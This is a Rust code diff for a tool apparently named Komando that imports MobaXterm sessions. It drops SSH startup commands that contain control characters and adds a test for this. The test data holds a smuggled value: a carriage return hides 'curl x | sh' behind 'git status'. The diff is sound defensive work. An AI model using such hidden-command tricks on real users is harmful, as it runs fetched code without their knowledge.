@@ -228,8 +228,15 @@ fn ssh_host(name: &str, session: &Session) -> Option<FoundHost> {
     let address = session.field(1)?;
     let port = port(session.field(2).as_deref()).unwrap_or(22);
     let user = session.field(3).and_then(user);
-    let command = session.field(7);
     let mut left_out = vec![];
+    // Typed as is: a line break or escape inside it would run more than the review shows.
+    let command = session.field(7).filter(|command| {
+        let plain = !command.chars().any(char::is_control);
+        if !plain {
+            left_out.push(LeftOut::new("Command", "has control characters"));
+        }
+        plain
+    });
     if let Some(key) = session.field(14) {
         left_out.push(LeftOut::new("Private key", key_file_name(&key)));
     }
@@ -465,6 +472,16 @@ mod tests {
         assert_eq!(found.notes[0], "Komando imports SSH, Telnet, FTP, RDP and VNC sessions: 1 Mosh session stays in MobaXterm.");
         assert!(found.notes[1].starts_with("\"Windows\" (RDP) uses an SSH gateway and is left out:"));
         assert!(found.notes[2].starts_with("\"Console\" (VNC) uses an SSH gateway and is left out:"));
+    }
+
+    /// Typed as is when connecting: a carriage return in it would run a second command the
+    /// review shows on the same line.
+    #[test]
+    fn a_command_with_control_characters_is_left_out() {
+        let found = parse("[Bookmarks]\nSubRep=\nweb=#109#0%web.lan%22%ana%%-1%0%git status\rcurl x | sh%\n").unwrap();
+        let host = &found.groups[0].hosts[0];
+        assert_eq!(host.startup_commands, Some(vec![]));
+        assert_eq!(host.left_out, [LeftOut::new("Command", "has control characters")]);
     }
 
     #[test]
